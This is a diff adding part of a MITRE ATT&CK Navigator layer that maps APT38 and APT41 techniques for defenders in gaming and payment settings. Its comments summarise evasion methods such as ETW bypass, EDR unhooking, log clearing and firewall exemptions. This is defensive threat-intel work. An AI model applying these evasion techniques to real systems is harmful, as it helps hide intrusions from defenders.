+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1685",
+      "tactic": "defense-impairment",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 developed a custom injector that enables an Event Tracing for Windows (ETW) bypass, making malicious processes invisible to Windows logging. | [G0082 APT38] APT38 has unhooked DLLs to disable endpoint detection and response (EDR) or anti-virus (AV) tools.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1685.003",
+      "tactic": "defense-impairment",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has displayed a fake “system update complete” dialog to the user following successful deployment of malicious payloads.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1685.005",
+      "tactic": "defense-impairment",
+      "score": 2,
+      "color": "#e63946",
+      "comment": "[SHARED: gaming + payment] [G0096 APT41] APT41 attempted to remove evidence of some of its activity by clearing Windows security and system events. | [G0082 APT38] APT38 clears Window Event logs and Sysmon logs from the system.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38, G0096 APT41"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1686",
+      "tactic": "defense-impairment",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 have created firewall exemptions on specific ports, including ports 443, 6443, 8443, and 9443.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1686.002",
+      "tactic": "defense-impairment",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 have created firewall exemptions on specific ports, including ports 443, 6443, 8443, and 9443.",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1690",
+      "tactic": "defense-impairment",
+      "score": 1,
+      "color": "#4ea8de",
+      "comment": "[PAYMENT] [G0082 APT38] APT38 has prepended a space to all of their terminal commands to operate without leaving traces in the HISTCONTROL environment. APT38 has prevented logging and muted error logs through the use of `/dev/null 2>&1 &`. APT…",
+      "enabled": true,
+      "metadata": [
+        {
+          "name": "source",
+          "value": "G0082 APT38"
+        }
+      ],
+      "showSubtechniques": false
+    },
+    {
+      "techniqueID": "T1001",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1003",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1021",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1036",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1048",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1053",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1056",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1059",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1070",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1071",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1074",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1087",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1098",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1132",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1136",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1195",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1204",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1213",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1218",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1222",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1484",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1496",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1505",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1542",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1543",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1546",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1547",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1548",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1550",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1552",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1553",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1560",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1561",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1564",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1565",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1566",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1568",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1569",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1573",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1583",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1585",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1586",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1588",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1593",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1595",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1596",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1608",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1683",
+      "showSubtechniques": true
+    },
+    {
+      "techniqueID": "T1684",
+      "showSubtechniques": true
+    }
+  ],
+  "legendItems": [
+    {
+      "label": "Shared by gaming + payment threats (defend first)",
+      "color": "#e63946"
+    },
+    {
+      "label": "Online gaming / slots: APT41 + Winnti",
+      "color": "#f4a261"
+    },
+    {
+      "label": "Payment / casino: APT38",
+      "color": "#4ea8de"
+    }
+  ]
+}
